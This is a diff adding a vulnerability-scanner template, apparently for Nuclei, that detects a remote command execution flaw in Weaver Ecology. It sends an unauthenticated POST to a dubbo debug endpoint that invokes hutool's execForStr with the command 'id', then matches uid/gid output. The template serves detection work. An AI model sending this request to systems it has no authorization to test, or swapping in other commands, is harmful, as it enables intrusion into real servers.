@@ -1,0 +1,38 @@
+id: ecology-execforstr-rce
+info:
+  name: Weaver Ecology ExecForStr Remote Command Execution
+  severity: critical
+  tags:
+  - weaver
+  - ecology
+  - rce
+  - dubbo
+  - hutool
+requests:
+- raw:
+  - 'POST /papi/esearch/data/devops/dubboApi/debug/method?interfaceName=cn.hutool.core.util.RuntimeUtil&methodName=execForStr
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/json
+
+
+    [["id"]]
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - uid=([0-9(a-z) ]+)gid=([0-9(a-z) ]+)
+  - type: word
+    part: all
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
